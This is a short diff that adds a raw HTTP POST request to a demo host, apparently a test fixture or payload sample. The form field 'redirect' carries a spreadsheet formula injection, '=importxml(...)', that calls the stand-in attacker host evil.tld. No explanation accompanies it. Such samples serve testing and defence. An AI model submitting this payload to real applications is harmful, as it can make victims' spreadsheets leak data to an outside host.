@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 64
+Connection: close
+
+redirect==importxml(\u0022http://evil.tld\u0022,\u0022//x\u0022)
